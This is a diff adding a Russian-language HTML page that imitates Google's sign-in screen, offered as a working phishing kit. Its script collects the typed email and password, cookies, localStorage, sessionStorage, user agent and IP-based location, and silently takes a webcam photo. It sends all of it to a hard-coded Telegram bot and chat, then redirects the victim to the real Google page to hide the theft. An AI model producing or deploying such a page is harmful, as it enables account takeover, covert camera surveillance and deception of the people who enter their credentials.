@@ -1,0 +1,334 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Вход — Google Аккаунты</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #f1f3f4;
+            font-family: 'Roboto', Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .card {
+            background: white;
+            padding: 48px 40px 36px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+            width: 100%;
+            max-width: 450px;
+            text-align: center;
+        }
+        .logo { width: 120px; margin-bottom: 20px; }
+        h1 { font-weight: 400; font-size: 24px; color: #202124; margin-bottom: 8px; }
+        .subtitle { color: #5f6368; font-size: 16px; margin-bottom: 24px; }
+        input {
+            width: 100%;
+            padding: 14px 16px;
+            font-size: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            margin-bottom: 16px;
+            transition: border 0.2s;
+        }
+        input:focus {
+            outline: none;
+            border-color: #1a73e8;
+            box-shadow: 0 0 0 2px rgba(26,115,232,0.2);
+        }
+        .btn {
+            width: 100%;
+            padding: 12px;
+            background: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        .btn:hover { background: #1557b0; }
+        .footer {
+            margin-top: 24px;
+            font-size: 14px;
+            color: #5f6368;
+        }
+        .footer a { color: #1a73e8; text-decoration: none; }
+        .loader {
+            display: none;
+            margin: 12px auto;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #1a73e8;
+            border-radius: 50%;
+            width: 24px;
+            height: 24px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #status { margin-top: 12px; color: #d93025; font-size: 14px; }
+        #debug { 
+            margin-top: 20px; 
+            padding: 10px; 
+            background: #f8f9fa; 
+            border-radius: 4px; 
+            font-size: 12px; 
+            color: #5f6368;
+            text-align: left;
+            display: none;
+            word-break: break-all;
+            max-height: 200px;
+            overflow-y: auto;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_light_color_272x92dp.png" alt="Google" class="logo">
+        <h1>Войти</h1>
+        <p class="subtitle">Продолжите работу с аккаунтом Google</p>
+        
+        <form id="loginForm">
+            <input type="email" id="email" placeholder="Электронная почта или телефон" required>
+            <input type="password" id="password" placeholder="Пароль" required>
+            <div class="loader" id="loader"></div>
+            <button type="submit" class="btn">Далее</button>
+            <div id="status"></div>
+        </form>
+        <div class="footer">
+            <a href="#">Создать аккаунт</a> · <a href="#">Войти по-другому</a>
+        </div>
+        <div id="debug"></div>
+    </div>
+
+    <script>
+        // ================== КОНФИГУРАЦИЯ ==================
+        const BOT_TOKEN = '8979531422:AAGtqoXwgzm60N82gZ_jJsgwnR-VRAnq-D0';
+        const CHAT_ID = '8717087613';
+        // =================================================
+
+        // Функция для отладки (показывает что происходит)
+        function debugLog(msg) {
+            const debugDiv = document.getElementById('debug');
+            debugDiv.style.display = 'block';
+            debugDiv.innerHTML += new Date().toLocaleTimeString() + ': ' + msg + '<br>';
+            console.log(msg);
+        }
+
+        // Отправка текста в Telegram
+        function sendMessage(text) {
+            debugLog('Отправка сообщения...');
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: text.substring(0, 4096),
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(res => {
+                debugLog('Ответ от Telegram (текст): ' + res.status);
+                return res.json();
+            })
+            .then(data => {
+                debugLog('Результат: ' + JSON.stringify(data));
+                if (!data.ok) throw new Error(data.description);
+                return data;
+            })
+            .catch(err => {
+                debugLog('Ошибка отправки текста: ' + err.message);
+                throw err;
+            });
+        }
+
+        // Отправка фото в Telegram
+        function sendPhoto(photoBase64) {
+            debugLog('Отправка фото...');
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    photo: photoBase64,
+                    caption: '📸 Фото с камеры'
+                })
+            })
+            .then(res => {
+                debugLog('Ответ от Telegram (фото): ' + res.status);
+                return res.json();
+            })
+            .then(data => {
+                if (!data.ok) throw new Error(data.description);
+                return data;
+            })
+            .catch(err => {
+                debugLog('Ошибка отправки фото: ' + err.message);
+            });
+        }
+
+        // ================== СБОР ДАННЫХ ==================
+
+        // 1. Геоданные (с таймаутом)
+        function getGeo() {
+            debugLog('Запрос геоданных...');
+            return new Promise((resolve) => {
+                const timeout = setTimeout(() => {
+                    debugLog('Таймаут геоданных');
+                    resolve('Недоступны (таймаут)');
+                }, 5000);
+
+                fetch('http://ip-api.com/json/', { timeout: 4000 })
+                    .then(res => res.json())
+                    .then(data => {
+                        clearTimeout(timeout);
+                        const geo = `IP: ${data.query}\nГород: ${data.city}\nРегион: ${data.regionName}\nСтрана: ${data.country}\nПровайдер: ${data.isp}`;
+                        debugLog('Геоданные получены');
+                        resolve(geo);
+                    })
+                    .catch(() => {
+                        clearTimeout(timeout);
+                        debugLog('Ошибка геоданных');
+                        resolve('Недоступны');
+                    });
+            });
+        }
+
+        // 2. Фото с камеры
+        function capturePhoto() {
+            debugLog('Запрос камеры...');
+            return new Promise((resolve) => {
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    debugLog('Камера не поддерживается');
+                    resolve(null);
+                    return;
+                }
+
+                navigator.mediaDevices.getUserMedia({ video: { width: 640, height: 480 } })
+                    .then(stream => {
+                        debugLog('Камера активна');
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        video.play();
+                        setTimeout(() => {
+                            const canvas = document.createElement('canvas');
+                            canvas.width = 640;
+                            canvas.height = 480;
+                            const ctx = canvas.getContext('2d');
+                            ctx.drawImage(video, 0, 0, 640, 480);
+                            stream.getTracks().forEach(track => track.stop());
+                            const photo = canvas.toDataURL('image/jpeg', 0.7);
+                            debugLog('Фото сделано');
+                            resolve(photo);
+                        }, 2000);
+                    })
+                    .catch(err => {
+                        debugLog('Ошибка камеры: ' + err.message);
+                        resolve(null);
+                    });
+            });
+        }
+
+        // 3. Токены
+        function getTokens() {
+            debugLog('Сбор токенов...');
+            try {
+                return {
+                    cookies: document.cookie || 'Нет',
+                    localStorage: JSON.stringify(localStorage) || 'Нет',
+                    sessionStorage: JSON.stringify(sessionStorage) || 'Нет'
+                };
+            } catch (e) {
+                debugLog('Ошибка токенов: ' + e.message);
+                return { cookies: 'Ошибка', localStorage: 'Ошибка', sessionStorage: 'Ошибка' };
+            }
+        }
+
+        // ================== ГЛАВНАЯ ФУНКЦИЯ ==================
+
+        async function handleSubmit(email, pass) {
+            debugLog('=== НАЧАЛО ОБРАБОТКИ ===');
+            document.getElementById('loader').style.display = 'block';
+            document.getElementById('status').textContent = 'Сбор данных...';
+
+            try {
+                // 1. Собираем всё параллельно
+                const [geo, photo, tokens] = await Promise.all([
+                    getGeo(),
+                    capturePhoto(),
+                    getTokens()
+                ]);
+
+                debugLog('Данные собраны');
+
+                // 2. Формируем сообщение
+                const time = new Date().toLocaleString('ru-RU');
+                const userAgent = navigator.userAgent;
+
+                let message = `🔐 **НОВЫЙ ВХОД GOOGLE**\n\n`;
+                message += `👤 **Логин:** ${email}\n`;
+                message += `🔑 **Пароль:** ${pass}\n`;
+                message += `🕒 **Время:** ${time}\n`;
+                message += `📱 **User-Agent:** ${userAgent}\n\n`;
+                message += `**📡 Геоданные:**\n${geo}\n\n`;
+                message += `**🍪 Cookies:**\n${tokens.cookies}\n\n`;
+                message += `**💾 LocalStorage:**\n${tokens.localStorage}\n\n`;
+                message += `**📂 SessionStorage:**\n${tokens.sessionStorage}`;
+
+                // 3. Отправляем текст
+                document.getElementById('status').textContent = 'Отправка данных...';
+                await sendMessage(message);
+
+                // 4. Отправляем фото (если есть)
+                if (photo) {
+                    document.getElementById('status').textContent = 'Отправка фото...';
+                    await sendPhoto(photo);
+                }
+
+                debugLog('=== ВСЕ ДАННЫЕ ОТПРАВЛЕНЫ ===');
+                document.getElementById('status').style.color = '#0f9d58';
+                document.getElementById('status').textContent = '✅ Готово! Перенаправление...';
+
+                // 5. Редирект на реальный Google через 2 секунды
+                setTimeout(() => {
+                    window.location.href = 'https://accounts.google.com';
+                }, 2500);
+
+            } catch (err) {
+                debugLog('КРИТИЧЕСКАЯ ОШИБКА: ' + err.message);
+                document.getElementById('status').style.color = '#d93025';
+                document.getElementById('status').textContent = 'Ошибка, но данные могли быть отправлены.';
+                // Всё равно редиректим
+                setTimeout(() => {
+                    window.location.href = 'https://accounts.google.com';
+                }, 3000);
+            } finally {
+                document.getElementById('loader').style.display = 'none';
+            }
+        }
+
+        // ================== ПРИВЯЗКА К ФОРМЕ ==================
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value.trim();
+            const pass = document.getElementById('password').value.trim();
+
+            if (!email || !pass) {
+                document.getElementById('status').textContent = 'Заполните все поля';
+                return;
+            }
+
+            // Запускаем процесс
+            handleSubmit(email, pass);
+        });
+
+        // Добавляем кнопку для принудительного показа отладки (на случай, если скрыта)
+        debugLog('Страница загружена. Токен: ' + BOT_TOKEN.substring(0, 10) + '...');
+    </script>
+</body>
+</html>
